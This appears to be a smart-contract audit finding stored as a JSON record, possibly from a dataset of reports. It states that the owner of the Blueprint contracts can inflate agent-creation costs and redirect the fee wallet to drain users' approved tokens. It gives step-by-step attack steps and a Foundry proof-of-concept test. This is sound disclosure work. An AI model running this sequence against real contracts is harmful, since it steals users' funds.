@@ -1,0 +1,60 @@
+{
+ "report_id": "9004",
+ "claimed_severity": "High",
+ "title": "Malicious owner can unilaterally redirect all user payments and inflate agent creation costs, draining user funds",
+ "target_contracts": [
+  "Blueprint",
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "setFeeCollectionWalletAddress",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "createAgentWithToken",
+  "createAgent",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp",
+  "payWithERC20",
+  "addPaymentAddress",
+  "initialize"
+ ],
+ "preconditions": [
+  "Owner is a regular EOA/multisig with no timelock in front of it",
+  "At least one payment token enabled via addPaymentAddress so paymentAddressEnableMp[token] == true",
+  "Users have granted the BlueprintV5 proxy an ERC20 approval for paid operations",
+  "Users hold balances of an accepted payment token and have standing approvals",
+  "Owner key is malicious, compromised, or socially engineered"
+ ],
+ "attacker_capabilities": [
+  "Contract owner (onlyOwner) privileges",
+  "Ability to call setFeeCollectionWalletAddress and setCreateAgentTokenCost at will",
+  "Ability to front-run or sandwich user transactions with parameter updates"
+ ],
+ "attack_steps": [
+  "Users interact normally, calling userTopUp and createAgentWithToken with fees going to the legitimate feeCollectionWalletAddress",
+  "Users leave standing ERC20 approvals on the proxy for convenience",
+  "Owner calls setCreateAgentTokenCost(token, type(uint256).max / 2) to set an astronomical creation cost",
+  "Owner calls setFeeCollectionWalletAddress(attackerWallet) to redirect the fee destination",
+  "Next user calls createAgentWithToken; createAgent reads the inflated cost and payWithERC20 executes safeTransferFrom(user, attackerWallet, cost), sweeping the user's balance",
+  "All future updateWorkerDeploymentConfig and userTopUp calls also route funds to the attacker wallet at owner-chosen costs"
+ ],
+ "claimed_impact": "The owner can unilaterally redirect all present and future protocol payments to an arbitrary wallet and inflate the agent creation/update cost so that a user's next paid call sweeps their entire approved balance, causing complete loss of funds covered by outstanding ERC20 approvals.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "function testOwnerCanRugUsersViaCostAndWallet() public {\n    address victim = makeAddr(\"victim\");\n    address attackerWallet = makeAddr(\"attackerWallet\");\n\n    // user onboards normally\n    mockToken.mint(victim, 1000e18);\n    vm.startPrank(victim);\n    mockToken.approve(address(blueprint), type(uint256).max);\n    vm.stopPrank();\n\n    // owner inflates cost and redirects fees\n    blueprint.setCreateAgentTokenCost(address(mockToken), 1000e18);\n    blueprint.setFeeCollectionWalletAddress(attackerWallet);\n\n    // victim attempts a normal agent creation\n    vm.prank(victim);\n    blueprint.createAgentWithToken(\n        projectId, \"proposal\", dummyAddress, \"https://server.crestal.network\", address(mockToken)\n    );\n\n    // victim's entire balance now sits in the attacker's wallet\n    assertEq(mockToken.balanceOf(attackerWallet), 1000e18);\n    assertEq(mockToken.balanceOf(victim), 0);\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "initialize",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "setUpdateCreateAgentTokenCost",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp"
+ ]
+}
